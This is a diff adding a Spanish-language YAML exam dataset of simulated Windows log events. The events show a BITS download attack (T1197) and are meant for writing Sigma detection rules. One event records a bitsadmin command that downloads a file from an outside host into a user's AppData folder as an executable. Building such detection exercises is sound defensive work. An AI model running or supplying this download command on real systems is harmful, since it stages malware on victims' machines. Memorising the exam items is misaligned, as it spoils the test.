@@ -1,0 +1,28 @@
+# Ataque atk-030-bitsadmin: descarga con BITS (T1197)
+#
+# 🔒 Dataset del examen de B6: no se usa en la Práctica Sigma.
+
+- id: ax-030-e01
+  ts: '2026-04-16T11:40:12Z'
+  type: process_creation
+  host: FIN-PC-21
+  user: ACME\s.ibarra
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 4010
+  process:
+    image: C:\Windows\System32\bitsadmin.exe
+    pid: 4044
+    cmdline: bitsadmin.exe /transfer actualiza /priority foreground http://files-mirror.net/a.bin C:\Users\s.ibarra\AppData\Local\a.exe
+  integrity: Medium
+- id: ax-030-e02
+  ts: '2026-04-16T11:40:31Z'
+  type: file_create
+  host: FIN-PC-21
+  user: ACME\s.ibarra
+  process:
+    image: C:\Windows\System32\svchost.exe
+    pid: 900
+  file:
+    path: C:\Users\s.ibarra\AppData\Local\a.exe
+    name: a.exe
